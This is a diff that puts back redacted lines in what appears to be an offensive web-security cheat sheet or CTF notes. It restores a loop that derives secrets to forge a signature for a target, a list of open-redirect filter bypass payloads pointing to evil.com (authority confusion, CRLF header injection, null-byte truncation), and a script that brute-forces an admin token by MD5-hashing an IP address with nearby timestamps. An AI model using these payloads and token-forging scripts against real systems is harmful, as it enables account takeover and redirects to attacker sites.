@@ -233,7 +233,7 @@ for id, sig in known_pairs:
     h = sha256(id.encode())
     for i in range(num_blocks):
         selector = h[i*8] % num_secrets
-        secret = <REDACTED>, sig, i)
+        secret = derive_secret_from_block(h, sig, i)
         secrets[selector] = secret
 
 # Forge for target
@@ -484,12 +484,12 @@ def extract_via_code(host, port):
 # ?redirect=, ?url=, ?next=, ?return=, ?returnTo=, ?continue=, ?dest=, ?go=
 
 # Bypass techniques for redirect validation:
-https://<EMAIL-REDACTED>          # URL authority confusion
+https://evil.com@target.com          # URL authority confusion
 https://target.com.evil.com          # Subdomain of attacker domain
 //evil.com                           # Protocol-relative URL
 /\evil.com                           # Backslash (nginx normalizes to //evil.com)
 /%0d%0aLocation:%20http://evil.com   # CRLF injection in redirect header
-https://<EMAIL-REDACTED>       # Null byte truncation
+https://target.com%00@evil.com       # Null byte truncation
 https://target.com?@evil.com         # Query string as authority
 /redirect?url=https://evil.com       # Double redirect chain
 ```
@@ -604,7 +604,7 @@ import hashlib, time
 admin_ip = '10.0.0.1'  # observed from server-status
 ts = int(time.time())
 for offset in range(-10, 10):
-    token = <REDACTED>'admin{admin_ip}{ts+offset}'.encode()).hexdigest()
+    token = hashlib.md5(f'admin{admin_ip}{ts+offset}'.encode()).hexdigest()
     print(token)
 "
 ```
